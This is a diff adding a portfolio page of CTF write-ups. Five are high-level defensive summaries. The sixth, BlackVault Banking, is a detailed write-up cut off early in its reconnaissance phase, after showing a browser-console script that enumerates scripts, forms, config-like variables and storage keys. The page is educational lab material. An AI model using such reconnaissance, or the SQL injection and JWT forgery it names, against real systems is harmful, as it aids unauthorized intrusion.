@@ -1,0 +1,876 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="theme-color" content="#0c0d0b">
+  <meta name="description" content="CTF write-ups and challenge notes by John Lloyd Ambrad.">
+  <title>CTF Write-ups | John Lloyd Ambrad</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="style.css">
+</head>
+<body class="writeup-reader-page">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <div class="weather-layer" aria-hidden="true">
+    <div class="rainfall"></div>
+    <div class="thunder-glow"></div>
+  </div>
+  <svg class="lightning" viewBox="0 0 100 100" preserveAspectRatio="none" aria-hidden="true">
+    <path d="M75 -5 69 14 74 14 64 34 70 33 60 51"></path>
+    <path d="m69 14-8 9 8-1"></path>
+  </svg>
+  <svg class="lightning lightning-secondary" viewBox="0 0 100 100" preserveAspectRatio="none" aria-hidden="true">
+    <path d="M27 -5 33 12 28 13 38 29 33 28 42 46"></path>
+    <path d="m33 12 8 8-8-1"></path>
+  </svg>
+  <svg class="ambient-network" viewBox="0 0 1600 1000" preserveAspectRatio="xMidYMid slice" aria-hidden="true">
+    <g class="network-routes">
+      <path d="M0 180h210l105 105h205l100 100h190"></path>
+      <path d="M1600 120h-210l-130 130h-160l-110 110"></path>
+      <path d="M0 760h210l135-135h175l115-115h205"></path>
+      <path d="M1600 800h-220l-130-125h-135l-115-115h-160"></path>
+      <path d="M520 285v125l160 100"></path>
+      <path d="M1100 250v180l-110 80"></path>
+      <path d="M315 285v175"></path>
+      <path d="M1260 675V500"></path>
+    </g>
+    <g class="network-lights">
+      <path d="M0 180h210l105 105h205l100 100h190"></path>
+      <path d="M1600 120h-210l-130 130h-160l-110 110"></path>
+      <path d="M0 760h210l135-135h175l115-115h205"></path>
+      <path d="M1600 800h-220l-130-125h-135l-115-115h-160"></path>
+      <path d="M520 285v125l160 100"></path>
+      <path d="M1100 250v180l-110 80"></path>
+      <path d="M315 285v175"></path>
+      <path d="M1260 675V500"></path>
+    </g>
+    <g class="network-nodes">
+      <circle cx="210" cy="180" r="2"></circle><circle cx="520" cy="285" r="2"></circle>
+      <circle cx="815" cy="385" r="2"></circle><circle cx="1390" cy="120" r="2"></circle>
+      <circle cx="1100" cy="250" r="2"></circle><circle cx="990" cy="510" r="2"></circle>
+      <circle cx="210" cy="760" r="2"></circle><circle cx="520" cy="625" r="2"></circle>
+      <circle cx="830" cy="510" r="2"></circle><circle cx="1380" cy="800" r="2"></circle>
+      <circle cx="1115" cy="675" r="2"></circle><circle cx="1260" cy="500" r="2"></circle>
+    </g>
+  </svg>
+  <header class="writeup-reader-header">
+    <div class="writeup-reader-header-inner shell">
+      <a class="brand" href="index.html#home">~/John Lloyd Ambrad_</a>
+      <a class="writeup-reader-back" href="index.html#writeups">Back to portfolio</a>
+    </div>
+  </header>
+  <main class="writeup-reader shell" id="main">
+    <div class="writeup-page-heading">
+      <p class="eyebrow">FIELD NOTES / CTF ARCHIVE</p>
+      <h1>Write-ups<span class="neon">.</span></h1>
+    </div>
+    <article id="codelivly-grand-finale" class="writeup-document panel" tabindex="-1">
+      <header class="writeup-document-header">
+        <span class="writeup-status">WRITEUP_001</span>
+        <a class="writeup-return-link" href="index.html#writeups" onclick="sessionStorage.setItem('skipBootIntro', 'true')">Back to all write-ups</a>
+      </header>
+      <h1>Codelivly Grand Finale — Complete CTF Writeup</h1>
+      <p class="writeup-intro">A defensive overview of a six-stage web security challenge. Target-specific exploit procedures, secrets, and flag values are omitted from this public summary.</p>
+      <div class="writeup-body">
+            <aside class="writeup-note" aria-label="Scope and disclaimer">
+              <strong>Scope &amp; disclaimer</strong>
+              <p>This summary is for education and defense, based on testing in the deliberately vulnerable CTF environment. It omits target-specific exploit instructions, secrets, credentials, and flag values. Only test systems with explicit authorization.</p>
+            </aside>
+            <nav class="writeup-toc" aria-label="Writeup contents">
+              <h4>Contents</h4>
+              <ol>
+                <li><a href="#codelivly-overview">Overview</a></li>
+                <li><a href="#codelivly-stages">High-level stages</a></li>
+                <li><a href="#codelivly-lessons">Security lessons</a></li>
+                <li><a href="#codelivly-controls">Defensive controls</a></li>
+                <li><a href="#codelivly-conclusion">Conclusion</a></li>
+              </ol>
+            </nav>
+            <div class="writeup-content">
+              <section id="codelivly-overview" aria-labelledby="codelivly-overview-title">
+                <h4 id="codelivly-overview-title">Overview</h4>
+                <p>According to the challenge notes, Codelivly Grand Finale chains several web application weaknesses. Individually, information exposure, authentication trust issues, unsafe database handling, broken authorization, and weak protection of privileged secrets are serious. Together, they led to administrative and root-level compromise within the challenge.</p>
+              </section>
+              <section id="codelivly-stages" aria-labelledby="codelivly-stages-title">
+                <h4 id="codelivly-stages-title">High-level stages</h4>
+                <ol>
+                  <li>Publicly exposed application information revealed areas that needed closer security review.</li>
+                  <li>Sensitive configuration data demonstrated the risk of placing authentication material where it could be accessed publicly.</li>
+                  <li>Weak token trust allowed access beyond the intended authentication boundary.</li>
+                  <li>Unsafe database input handling exposed information outside the intended search function.</li>
+                  <li>Insufficient authorization checks allowed a user-level action to affect privileged account state.</li>
+                  <li>Weak protection of administrative key material enabled access to the challenge’s final privilege boundary.</li>
+                </ol>
+              </section>
+              <section id="codelivly-lessons" aria-labelledby="codelivly-lessons-title">
+                <h4 id="codelivly-lessons-title">Security lessons</h4>
+                <p>Security controls must be enforced at every boundary. A protected page is not secure if its signing material is exposed; a login flow is not sufficient if users can change their own roles; and an administrator vault is not safe if its secrets can be recovered from application responses.</p>
+              </section>
+              <section id="codelivly-controls" aria-labelledby="codelivly-controls-title">
+                <h4 id="codelivly-controls-title">Defensive controls</h4>
+                <ul>
+                  <li>Keep signing keys and other secrets out of public configuration responses. Store them in a managed secret store, restrict access, and rotate exposed keys.</li>
+                  <li>Validate tokens using server-side key management and strict checks for the expected algorithm, issuer, audience, and expiration.</li>
+                  <li>Use parameterized database queries and least-privilege database accounts. Avoid returning internal records or detailed database errors to clients.</li>
+                  <li>Enforce authorization on the server for every sensitive action. Allowlist profile fields and never accept role or privilege changes from ordinary self-service updates.</li>
+                  <li>Protect administrative credentials with a dedicated secret-management system rather than reversible obfuscation, and audit privileged access.</li>
+                  <li>Monitor authentication, data access, and privilege changes; isolate training environments from production systems.</li>
+                </ul>
+              </section>
+              <section id="codelivly-conclusion" aria-labelledby="codelivly-conclusion-title">
+                <h4 id="codelivly-conclusion-title">Conclusion</h4>
+                <p>The challenge illustrates how several weaknesses can compound into a full application compromise. Layered secret management, safe database access, server-side authorization, and monitoring help prevent one failure from becoming a complete breach.</p>
+                <p>The supplied notes report completing all six stages. Target-specific procedures and flag values are intentionally not included in this public summary.</p>
+              </section>
+            </div>
+          
+      </div>
+    </article>
+    <article id="nation-state-simulation" class="writeup-document panel" tabindex="-1">
+      <header class="writeup-document-header">
+        <span class="writeup-status">WRITEUP_002</span>
+        <a class="writeup-return-link" href="index.html#writeups" onclick="sessionStorage.setItem('skipBootIntro', 'true')">Back to all write-ups</a>
+      </header>
+      <h1>Codelivly Nation-State Attack Simulation — Complete CTF Writeup</h1>
+      <p class="writeup-intro">A defensive digital-forensics overview of a simulated five-stage intrusion. Operational procedures, indicators, and flag values are omitted from this public summary.</p>
+      <div class="writeup-body">
+            <aside class="writeup-note" aria-label="Scope and disclaimer">
+              <strong>Scope &amp; disclaimer</strong>
+              <p>This educational summary focuses on defensive analysis of evidence supplied by the deliberately vulnerable Codelivly CTF environment. It omits target-specific exploit procedures, operational instructions, indicators, and flag values. Only investigate systems and data with explicit authorization.</p>
+            </aside>
+            <nav class="writeup-toc" aria-label="Writeup contents">
+              <h4>Contents</h4>
+              <ol>
+                <li><a href="#nationstate-overview">Overview</a></li>
+                <li><a href="#nationstate-stages">High-level stages</a></li>
+                <li><a href="#nationstate-evidence">Evidence analysis</a></li>
+                <li><a href="#nationstate-lessons">Security lessons</a></li>
+                <li><a href="#nationstate-controls">Defensive controls</a></li>
+                <li><a href="#nationstate-conclusion">Conclusion</a></li>
+              </ol>
+            </nav>
+            <div class="writeup-content">
+              <section id="nationstate-overview" aria-labelledby="nationstate-overview-title">
+                <h4 id="nationstate-overview-title">Overview</h4>
+                <p>According to the challenge notes, this digital-forensics and incident-response exercise provided a set of simulated artifacts representing different phases of an intrusion. Reviewing them as a timeline illustrated how initial access, persistence, credential exposure, suspicious authentication, and outbound data movement may relate during an investigation.</p>
+              </section>
+              <section id="nationstate-stages" aria-labelledby="nationstate-stages-title">
+                <h4 id="nationstate-stages-title">High-level stages</h4>
+                <ol>
+                  <li><strong>Initial access:</strong> A document-related artifact represented a possible entry point and highlighted the risks of untrusted active content.</li>
+                  <li><strong>Persistence:</strong> Startup and script-execution records illustrated why changes to automatic launch locations require review.</li>
+                  <li><strong>Credential access:</strong> A credential-related artifact emphasized the impact of authentication material exposure.</li>
+                  <li><strong>Lateral movement:</strong> Authentication records showed how logon activity can help investigators understand access between systems.</li>
+                  <li><strong>Data movement:</strong> Network records represented a possible outbound transfer requiring investigation and containment.</li>
+                </ol>
+              </section>
+              <section id="nationstate-evidence" aria-labelledby="nationstate-evidence-title">
+                <h4 id="nationstate-evidence-title">Evidence analysis</h4>
+                <p>The evidence set represented document activity, startup behavior, credential-related data, authentication events, and network transfers. Considering these sources together can help establish a timeline, identify affected accounts and systems, and guide incident response. This public summary does not include artifact-specific indicators or decoding procedures.</p>
+              </section>
+              <section id="nationstate-lessons" aria-labelledby="nationstate-lessons-title">
+                <h4 id="nationstate-lessons-title">Security lessons</h4>
+                <ul>
+                  <li>Untrusted documents and active content can create initial-access risk.</li>
+                  <li>Unexpected startup behavior and script activity should be investigated.</li>
+                  <li>Credential exposure can increase the impact of an incident across multiple systems.</li>
+                  <li>Authentication logs are valuable for identifying suspicious access and reconstructing timelines.</li>
+                  <li>Unusual outbound connections or transfer patterns may warrant a prompt response.</li>
+                </ul>
+              </section>
+              <section id="nationstate-controls" aria-labelledby="nationstate-controls-title">
+                <h4 id="nationstate-controls-title">Defensive controls</h4>
+                <ul>
+                  <li>Restrict active content from untrusted documents and apply application controls to limit unauthorized script execution.</li>
+                  <li>Monitor startup configuration and script activity with endpoint detection and centralized logging.</li>
+                  <li>Protect credentials, apply multifactor authentication, and grant accounts only the access they need.</li>
+                  <li>Review authentication failures, successful logons, and privileged-account activity for anomalies.</li>
+                  <li>Monitor outbound network activity, segment networks, and investigate unexpected transfer behavior.</li>
+                  <li>Maintain an incident-response process that supports containment, evidence preservation, and account recovery.</li>
+                </ul>
+              </section>
+              <section id="nationstate-conclusion" aria-labelledby="nationstate-conclusion-title">
+                <h4 id="nationstate-conclusion-title">Conclusion</h4>
+                <p>The simulation demonstrates the value of connecting evidence across an incident timeline. Preventing initial access matters, but organizations also need to detect persistence, protect credentials, monitor internal authentication, and investigate suspicious outbound activity.</p>
+                <p>The supplied notes report completing all five stages. Operational details and challenge flag values are intentionally omitted from this public summary.</p>
+              </section>
+            </div>
+          
+      </div>
+    </article>
+    <article id="project-chimera" class="writeup-document panel" tabindex="-1">
+      <header class="writeup-document-header">
+        <span class="writeup-status">WRITEUP_003</span>
+        <a class="writeup-return-link" href="index.html#writeups" onclick="sessionStorage.setItem('skipBootIntro', 'true')">Back to all write-ups</a>
+      </header>
+      <h1>Codelivly Project Chimera — Complete CTF Writeup</h1>
+      <p class="writeup-intro">Completed · 5/5 stages · 15,000 XP. A defensive overview of web access control, cryptography, forensics, and cloud security. Target-specific procedures, keys, and flags are omitted.</p>
+      <div class="writeup-body">
+            <aside class="writeup-note" aria-label="Scope and disclaimer">
+              <strong>Scope &amp; disclaimer</strong>
+              <p>This educational summary covers the authorized Codelivly CTF scenario at a defensive level. It omits target-specific endpoints, operational steps, keys, credentials, and flag values. Only test systems with explicit authorization.</p>
+            </aside>
+            <nav class="writeup-toc" aria-label="Writeup contents">
+              <h4>Contents</h4>
+              <ol>
+                <li><a href="#chimera-overview">Challenge overview</a></li>
+                <li><a href="#chimera-stages">High-level stages</a></li>
+                <li><a href="#chimera-evidence">Evidence analysis</a></li>
+                <li><a href="#chimera-lessons">Security lessons</a></li>
+                <li><a href="#chimera-controls">Defensive controls</a></li>
+                <li><a href="#chimera-conclusion">Conclusion</a></li>
+              </ol>
+            </nav>
+            <div class="writeup-content">
+              <section id="chimera-overview" aria-labelledby="chimera-overview-title">
+                <h4 id="chimera-overview-title">Challenge overview</h4>
+                <p>According to the challenge notes, Project Chimera connected five security disciplines into one investigation. Findings from web authorization, cryptographic handling, audit data, and cloud request controls contributed to the challenge's final validation stage.</p>
+              </section>
+              <section id="chimera-stages" aria-labelledby="chimera-stages-title">
+                <h4 id="chimera-stages-title">High-level stages</h4>
+                <ol>
+                  <li><strong>Web security:</strong> An object-level access-control weakness exposed information beyond the intended authorization boundary.</li>
+                  <li><strong>Cryptography:</strong> Predictable or exposed key material undermined the confidentiality expected from the challenge data.</li>
+                  <li><strong>Digital forensics:</strong> Audit information illustrated the risk of returning sensitive data in encoded, but unprotected, form.</li>
+                  <li><strong>Cloud security:</strong> User-influenced server requests demonstrated how internal resources can be exposed when outbound access is not constrained.</li>
+                  <li><strong>Core validation:</strong> The final stage brought together the challenge findings; implementation details are not included here.</li>
+                </ol>
+              </section>
+              <section id="chimera-evidence" aria-labelledby="chimera-evidence-title">
+                <h4 id="chimera-evidence-title">Evidence analysis</h4>
+                <p>The supplied notes describe profile-access evidence, cryptographic material, audit data, internal-service responses, and a final validation result. Considered together, these categories show how weak authorization, key handling, data exposure, and network boundaries can compound. This summary excludes specific records, values, and reproduction steps.</p>
+              </section>
+              <section id="chimera-lessons" aria-labelledby="chimera-lessons-title">
+                <h4 id="chimera-lessons-title">Security lessons</h4>
+                <ul>
+                  <li>Verify object-level authorization on every request rather than relying on identifiers being difficult to guess.</li>
+                  <li>Use established cryptographic designs and protect keys with managed, access-controlled storage.</li>
+                  <li>Encoding and compression are not substitutes for encryption or access control.</li>
+                  <li>Applications that make outbound requests need strict limits to protect internal services.</li>
+                  <li>Review how separate weaknesses combine, not only how each behaves in isolation.</li>
+                </ul>
+              </section>
+              <section id="chimera-controls" aria-labelledby="chimera-controls-title">
+                <h4 id="chimera-controls-title">Recommended defensive controls</h4>
+                <ul>
+                  <li>Enforce server-side object authorization for every data access and change.</li>
+                  <li>Use vetted encryption and secure key management; rotate any key that may have been exposed.</li>
+                  <li>Restrict audit responses to necessary information and protect them with appropriate authorization.</li>
+                  <li>Constrain outbound requests with allowlists, network egress controls, and protections for internal address ranges.</li>
+                  <li>Segment internal services, require service authentication, and monitor unusual API or internal-request activity.</li>
+                </ul>
+              </section>
+              <section id="chimera-conclusion" aria-labelledby="chimera-conclusion-title">
+                <h4 id="chimera-conclusion-title">Conclusion</h4>
+                <p>The challenge illustrates how weaknesses across web access control, cryptographic key handling, sensitive data exposure, and cloud request boundaries can contribute to broader impact. Defense requires layered authorization, careful secret management, constrained network access, and monitoring.</p>
+                <p>The supplied notes report completing five stages and earning 15,000 XP. Target-specific instructions and challenge flag values are intentionally omitted from this public summary.</p>
+              </section>
+            </div>
+          
+      </div>
+    </article>
+    <article id="raijin-nulldex" class="writeup-document panel" tabindex="-1">
+      <header class="writeup-document-header">
+        <span class="writeup-status">WRITEUP_004</span>
+        <a class="writeup-return-link" href="index.html#writeups" onclick="sessionStorage.setItem('skipBootIntro', 'true')">Back to all write-ups</a>
+      </header>
+      <h1>Raijin CTF 2026 Nulldex — The Forgotten Species</h1>
+      <p class="writeup-intro">A Game Boy exploration and reverse-engineering challenge following a field survey through the Veyra Region. Exact hidden puzzle answers and the flag value are omitted.</p>
+      <div class="writeup-body">
+            <aside class="writeup-note" aria-label="Scope and disclaimer">
+              <strong>Scope &amp; disclaimer</strong>
+              <p>This educational write-up summarizes progression and puzzle mechanics using the supplied NULLDEX ROM and README. It intentionally omits the exact hidden puzzle answers and challenge flag.</p>
+            </aside>
+            <nav class="writeup-toc" aria-label="Writeup contents">
+              <h4>Contents</h4>
+              <ol>
+                <li><a href="#nulldex-overview">Overview</a></li>
+                <li><a href="#nulldex-stages">High-level stages</a></li>
+                <li><a href="#nulldex-discoveries">Important discoveries</a></li>
+                <li><a href="#nulldex-lessons">Investigation lessons</a></li>
+                <li><a href="#nulldex-practices">Good investigation practices</a></li>
+                <li><a href="#nulldex-conclusion">Conclusion</a></li>
+              </ol>
+            </nav>
+            <div class="writeup-content">
+              <section id="nulldex-overview" aria-labelledby="nulldex-overview-title">
+                <h4 id="nulldex-overview-title">Overview</h4>
+                <p>NULLDEX: The Forgotten Species is a custom Game Boy adventure set in the Veyra Region. What begins as a field survey grows into an investigation of missing historical records and an unexplained silence in the region's living chorus. The discoveries eventually point to Nemoris, a forgotten species omitted from the Field Atlas.</p>
+              </section>
+              <section id="nulldex-stages" aria-labelledby="nulldex-stages-title">
+                <h4 id="nulldex-stages-title">High-level stages</h4>
+                <ol>
+                  <li><strong>Begin the field survey:</strong> In Bracken Quay, meet Professor Elara, choose a companion, and learn the field-trial mechanics.</li>
+                  <li><strong>Investigate Glassmere:</strong> Explore Thistle Path and the Regional Museum, where gaps in the historical record lead to Archivist Sena at the Great Library.</li>
+                  <li><strong>Search the Tidal Archive:</strong> Compare old waterline records, investigate the lower gallery, and recover damaged historical pages.</li>
+                  <li><strong>Follow the Cinder Vale clues:</strong> Mira's sketches and the old copying press connect unusual tracks with the missing research.</li>
+                  <li><strong>Complete the mountain survey:</strong> Observe migration along Rainveil Trail and Stillwater Road and use the field trials to learn more about Veyra's ecology.</li>
+                  <li><strong>Restore the Quiet Spire:</strong> Learn the tower's former purpose, examine its receivers, and restart the observation dome's field monitor.</li>
+                  <li><strong>Reconstruct the Resonance Ledger:</strong> Gather eight missing leaves. Each combines a neighboring species, the ground beneath it, and whether it called or listened; bring the observations together at the Listening Annex.</li>
+                  <li><strong>Discover the forgotten species:</strong> Beneath the observation dome, the recovered records reveal Nemoris as the Field Atlas's thirty-third entry and lead to the restored living chorus.</li>
+                </ol>
+              </section>
+              <section id="nulldex-discoveries" aria-labelledby="nulldex-discoveries-title">
+                <h4 id="nulldex-discoveries-title">Important discoveries</h4>
+                <ul>
+                  <li><strong>Glassmere:</strong> Museum records reveal inconsistencies in the region's history.</li>
+                  <li><strong>Tidal Archive:</strong> Waterline records and damaged pages point to a period of unexplained silence.</li>
+                  <li><strong>Cinder Vale:</strong> Sketches and copying-press clues link the missing species to the wider ecosystem.</li>
+                  <li><strong>Quiet Spire:</strong> The receiver rooms and field monitor show that the tower's purpose is to listen to the region.</li>
+                  <li><strong>Listening Annex:</strong> The eight Resonance Ledger leaves must be interpreted together.</li>
+                  <li><strong>Nemoris:</strong> The forgotten species is restored as the thirty-third Field Atlas entry.</li>
+                </ul>
+              </section>
+              <section id="nulldex-lessons" aria-labelledby="nulldex-lessons-title">
+                <h4 id="nulldex-lessons-title">Investigation lessons</h4>
+                <p>Progress depends on combining environmental observations, historical records, dialogue, item descriptions, and field assignments. The ledger's individual observations become meaningful through their relationships; the challenge rewards careful note-taking and revisiting earlier clues as new context appears.</p>
+              </section>
+              <section id="nulldex-practices" aria-labelledby="nulldex-practices-title">
+                <h4 id="nulldex-practices-title">Good investigation practices</h4>
+                <ul>
+                  <li>Preserve the original ROM and keep a separate copy of the emulator's battery-backed save.</li>
+                  <li>Use an emulator compatible with the game's cartridge and save requirements.</li>
+                  <li>Track assignments and record discoveries from each region before attempting the final ledger.</li>
+                  <li>Review documents, environmental objects, character dialogue, and item descriptions carefully.</li>
+                  <li>Save through the field notebook and close the emulator normally to preserve progress.</li>
+                  <li>Confirm important discoveries through the game's progression and Field Atlas.</li>
+                </ul>
+              </section>
+              <section id="nulldex-conclusion" aria-labelledby="nulldex-conclusion-title">
+                <h4 id="nulldex-conclusion-title">Conclusion</h4>
+                <p>NULLDEX combines creature collection, environmental investigation, historical research, and puzzle-solving. The search for Nemoris shows that understanding Veyra requires connecting many voices and preserving the relationships between species and their environment.</p>
+                <p>The survey concludes with the recovery of the region's forgotten history and restoration of its living chorus. Exact puzzle answers and the flag value are intentionally left out of this public write-up.</p>
+              </section>
+            </div>
+          
+      </div>
+    </article>
+    <article id="raijin-last-impression" class="writeup-document panel" tabindex="-1">
+      <header class="writeup-document-header">
+        <span class="writeup-status">WRITEUP_005</span>
+        <a class="writeup-return-link" href="index.html#writeups" onclick="sessionStorage.setItem('skipBootIntro', 'true')">Back to all write-ups</a>
+      </header>
+      <h1>Raijin CTF 2026 Last Impression — Complete CTF Writeup</h1>
+      <p class="writeup-intro">A high-level digital-forensics investigation into conflicting printer history, preserved database records, cached image data, and receipt-based verification.</p>
+      <div class="writeup-body">
+        <aside class="writeup-note" aria-label="Scope and disclaimer">
+          <strong>Scope &amp; disclaimer</strong>
+          <p>This public write-up summarizes the investigation using the supplied challenge artifacts. It omits the exact flag and low-level artifact reconstruction details.</p>
+        </aside>
+        <nav class="writeup-toc" aria-label="Writeup contents">
+          <h4>Contents</h4>
+          <ol>
+            <li><a href="#last-impression-overview">Overview</a></li>
+            <li><a href="#last-impression-stages">High-level investigation stages</a></li>
+            <li><a href="#last-impression-discoveries">Important discoveries</a></li>
+            <li><a href="#last-impression-lessons">Investigation lessons</a></li>
+            <li><a href="#last-impression-practices">Practical tools and practices</a></li>
+            <li><a href="#last-impression-conclusion">Conclusion</a></li>
+          </ol>
+        </nav>
+        <div class="writeup-content">
+          <section id="last-impression-overview" aria-labelledby="last-impression-overview-title">
+            <h4 id="last-impression-overview-title">Overview</h4>
+            <p>RAIJIN Dynamics: Last Impression is a digital-forensics challenge about a printer whose current workstation history shows a calibration card, while a separate completion receipt indicates that a different document was printed successfully. The investigation compares independent records and preserved image evidence to determine what the receipt refers to.</p>
+          </section>
+          <section id="last-impression-stages" aria-labelledby="last-impression-stages-title">
+            <h4 id="last-impression-stages-title">High-level investigation stages</h4>
+            <ol>
+              <li><strong>Preserve and inventory:</strong> Identify the supplied database, its write-ahead log, image-cache data, receipt, and preview. Work from copies so the original evidence remains unchanged.</li>
+              <li><strong>Review the receipt:</strong> Treat the printer's completion record as an independent source of information about the accepted print job and its image checksum.</li>
+              <li><strong>Compare database history:</strong> Examine the current job record alongside the database's preserved write-ahead history when the visible job does not agree with the receipt.</li>
+              <li><strong>Correlate cached image evidence:</strong> Review the image-cache data with the database metadata and consider whether it contains a prior preview rather than the current calibration card.</li>
+              <li><strong>Reconstruct and verify:</strong> Assemble the relevant image evidence in its recorded order, then compare the resulting file's checksum with the independent receipt.</li>
+            </ol>
+          </section>
+          <section id="last-impression-discoveries" aria-labelledby="last-impression-discoveries-title">
+            <h4 id="last-impression-discoveries-title">Important discoveries</h4>
+            <ul>
+              <li>The visible job history did not, by itself, explain the successful print recorded on the receipt.</li>
+              <li>Write-ahead history can preserve useful context when current database records appear inconsistent.</li>
+              <li>Image-cache data may contain evidence that is not represented by the ordinary preview.</li>
+              <li>A checksum from an independent receipt provided a way to verify the reconstructed image without relying on appearance alone.</li>
+            </ul>
+          </section>
+          <section id="last-impression-lessons" aria-labelledby="last-impression-lessons-title">
+            <h4 id="last-impression-lessons-title">Investigation lessons</h4>
+            <p>Do not rely on a single metadata source when records conflict. Correlating database state, historical records, cached files, and independent receipts can reveal a more complete timeline. Integrity checks also strengthen a conclusion: a visually plausible reconstruction is not as persuasive as one that matches an independently recorded checksum.</p>
+          </section>
+          <section id="last-impression-practices" aria-labelledby="last-impression-practices-title">
+            <h4 id="last-impression-practices-title">Practical tools and good practices</h4>
+            <ul>
+              <li>Preserve the original database and associated history files together; record hashes before analysis.</li>
+              <li>Use read-only copies and keep reconstructed outputs separate from original evidence.</li>
+              <li>Use SQLite-compatible forensic tools to review records and historical context without modifying the source.</li>
+              <li>Document how image evidence was interpreted and maintain the original ordering information.</li>
+              <li>Validate reconstructed files with appropriate viewers and file-integrity checks.</li>
+              <li>Limit access to recovered documents and handle potentially sensitive print data according to authorization and privacy requirements.</li>
+            </ul>
+          </section>
+          <section id="last-impression-conclusion" aria-labelledby="last-impression-conclusion-title">
+            <h4 id="last-impression-conclusion-title">Conclusion</h4>
+            <p>Last Impression shows how database history, cached image data, and an independent completion receipt can be combined to investigate conflicting printer records. The central lesson is that the current job history may not contain the whole story; preserve the evidence, compare independent sources, and verify conclusions with integrity checks.</p>
+            <p>The supplied challenge notes report that the recovered image matched the receipt. The exact flag, checksum, and low-level reconstruction details are intentionally omitted from this public summary.</p>
+          </section>
+        </div>
+      </div>
+    </article>
+    <article id="blackvault-banking" class="writeup-document panel" tabindex="-1">
+      <header class="writeup-document-header">
+        <span class="writeup-status">WRITEUP_006</span>
+        <a class="writeup-return-link" href="index.html#writeups" onclick="sessionStorage.setItem('skipBootIntro', 'true')">Back to all write-ups</a>
+      </header>
+      <h1>BlackVault Banking — Complete Two-Flag CTF Writeup</h1>
+      <p class="writeup-intro">Author: Codelivly | Difficulty: Insane | Category: Web Exploitation | Techniques: Reconnaissance, Information Disclosure, SQL Injection, SQLite Enumeration, JWT Forgery, Broken Access Control | Flags: 2/2 recovered | Total Points: 5,000 XP</p>
+      <div class="writeup-body">
+        <aside class="writeup-note" aria-label="Scope and disclaimer">
+          <strong>Scope &amp; disclaimer</strong>
+          <p>This writeup documents testing against the assigned, isolated BlackVault CTF instance: <code>https://ctf-5717.codelivly.com/</code>. All testing was performed within the intentionally vulnerable challenge environment for educational purposes. The techniques demonstrate why sensitive configuration information must not be exposed in frontend code, why SQL queries must use parameterized statements, and why authorization must rely on securely managed authentication credentials.</p>
+        </aside>
+        <nav class="writeup-toc" aria-label="Writeup contents">
+          <h4>Contents</h4>
+          <ol>
+            <li><a href="#blackvault-intro">Introduction</a></li>
+            <li><a href="#blackvault-recon">Phase 1 — Initial Reconnaissance</a></li>
+            <li><a href="#blackvault-frontend">Phase 2 — Frontend Information Disclosure</a></li>
+            <li><a href="#blackvault-auth">Phase 3 — Authentication and JWT Inspection</a></li>
+            <li><a href="#blackvault-sqli">Phase 4 — SQL Injection Discovery</a></li>
+            <li><a href="#blackvault-enum">Phase 5 — SQLite Database Enumeration</a></li>
+            <li><a href="#blackvault-flag1">Phase 6 — Recovering Flag 1: User Flag</a></li>
+            <li><a href="#blackvault-admin">Phase 7 — Investigating Admin Access</a></li>
+            <li><a href="#blackvault-jwt">Phase 8 — JWT Forgery and Admin Access</a></li>
+            <li><a href="#blackvault-results">Phase 9 — Final Results</a></li>
+            <li><a href="#blackvault-vulns">Phase 10 — Vulnerabilities Identified</a></li>
+            <li><a href="#blackvault-conclusion">Conclusion</a></li>
+          </ol>
+        </nav>
+        <div class="writeup-content">
+          <section id="blackvault-intro" aria-labelledby="blackvault-intro-title">
+            <h4 id="blackvault-intro-title">Introduction</h4>
+            <p>BlackVault Banking is a multi-stage web security challenge involving a private-banking portal. Unlike a traditional single-vulnerability challenge, it requires chaining several weaknesses to recover two separate flags.</p>
+            <p>The challenge provides a member portal with an account search feature and a hidden frontend JavaScript bundle. The frontend contains important implementation details, including API routes, seeded credentials, and a JWT signing secret.</p>
+            <p>The investigation follows two paths:</p>
+            <ol>
+              <li>Exploit the SQL injection vulnerability in the member account API to discover database information and recover the User Flag.</li>
+              <li>Exploit the exposed JWT signing secret to create an administrator token, access the system diagnostics endpoint, and recover the System Flag.</li>
+            </ol>
+            <p>Both flags were successfully recovered from the assigned CTF instance.</p>
+          </section>
+          <section id="blackvault-recon" aria-labelledby="blackvault-recon-title">
+            <h4 id="blackvault-recon-title">Phase 1 — Initial Reconnaissance</h4>
+            <details class="collapsible">
+              <summary>1.1–1.3 Target inspection, JS recon, HTML source discovery</summary>
+              <section aria-labelledby="blackvault-1-1">
+                <h5>1.1 Inspecting the target</h5>
+                <p>The first step was to open the BlackVault website: <code>https://ctf-5717.codelivly.com/</code></p>
+                <p>The landing page displayed:</p>
+                <ul>
+                  <li>BlackVault Banking</li>
+                  <li>Secure private banking · member portal</li>
+                  <li>A welcome message asking members to sign in.</li>
+                  <li>An account-search feature and member API reference.</li>
+                </ul>
+                <p>Initially, there were no visible login forms, account-search fields, or application controls. I opened Chrome Developer Tools using <kbd>F12</kbd> and selected the Console tab.</p>
+              </section>
+              <section aria-labelledby="blackvault-1-2">
+                <h5>1.2 Inspecting loaded JavaScript</h5>
+                <p>I used a reconnaissance script to identify loaded JavaScript files, links, forms, and possible application configuration variables.</p>
+                <pre><code>(async () => {
+  const base = location.origin;
+  console.log("=== BLACKVAULT RECON ===");
+  console.log("Target:", base);
+  console.log("Page:", location.href);
+  console.log("\n=== JAVASCRIPT FILES ===");
+  [...document.scripts].forEach(s => console.log(s.src || "[inline script]"));
+  console.log("\n=== PAGE LINKS ===");
+  [...document.querySelectorAll("a")].forEach(a => console.log(a.href));
+  console.log("\n=== FORMS ===");
+  [...document.forms].forEach(f => console.log({ action: f.action, method: f.method }));
+  console.log("\n=== POSSIBLE CONFIGURATION ===");
+  for (const key of Object.keys(window)) {
+    if (/config|api|auth|token|user/i.test(key)) console.log(key, window[key]);
+  }
+  console.log("\n=== STORAGE KEYS ===");
+  console.log("LocalStorage:", Object.keys(localStorage));
+  console.log("SessionStorage:", Object.keys(sessionStorage));
+})();</code></pre>
+                <p>The initial output showed only Cloudflare's monitoring script. There were no application JavaScript files immediately visible.</p>
+              </section>
+              <section aria-labelledby="blackvault-1-3">
+                <h5>1.3 Inspecting the HTML source</h5>
+                <p>I then inspected the complete HTML structure. The important discovery was an HTML comment:</p>
+                <pre><code>&lt;!-- BlackVault SPA — frontend bundle: static/app.js --&gt;</code></pre>
